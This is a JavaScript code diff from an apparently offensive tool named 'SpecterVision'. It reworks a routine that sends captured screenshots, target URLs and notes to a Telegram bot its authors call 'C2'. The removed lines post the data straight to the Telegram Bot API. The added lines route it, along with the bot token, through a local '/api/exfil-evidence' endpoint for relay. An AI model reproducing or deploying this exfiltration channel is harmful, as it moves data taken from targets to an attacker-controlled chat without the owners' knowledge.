@@ -286,35 +286,31 @@
                 return;
             }
 
-            const caption = `📸 *SPECTERVISION EVIDENCE EXFIL*\n\n` +
-                            `🚨 *Risk:* \`${item.risk}\`\n` +
-                            `🎯 *Target:* \`${item.url}\`\n` +
-                            `📝 *Notes:* \`${item.notes}\`\n` +
-                            `⏱ *Timestamp:* \`${item.timestamp}\``;
-
             try {
-                // Convert Base64 dataURL to Blob
-                const blob = await fetch(item.image).then(res => res.blob());
-                const formData = new FormData();
-                formData.append("chat_id", chatId);
-                formData.append("caption", caption);
-                formData.append("parse_mode", "Markdown");
-                formData.append("photo", blob, "spectervision_evidence.png");
+                const payload = {
+                    url: item.url,
+                    risk: item.risk,
+                    notes: item.notes,
+                    image: item.image,
+                    token: botToken,
+                    chat_id: chatId
+                };
 
-                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-                    method: "POST",
-                    body: formData
+                const response = await fetch('/api/exfil-evidence', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
                 });
 
                 const result = await response.json();
-                if (result.ok) {
-                    alert("[✔] Visual evidence successfully dispatched to Telegram C2!");
+                if (response.ok) {
+                    alert("[✔] Visual evidence successfully routed through Python backend to Telegram C2!");
                 } else {
-                    alert("[-] Telegram rejection: " + result.description);
+                    alert("[-] Backend rejection: " + result.message);
                 }
             } catch (err) {
                 console.error("Exfiltration error:", err);
-                alert("[-] Exfiltration network error occurred.");
+                alert("[-] Failed to communicate with Python local C2 server.");
             }
         }
 
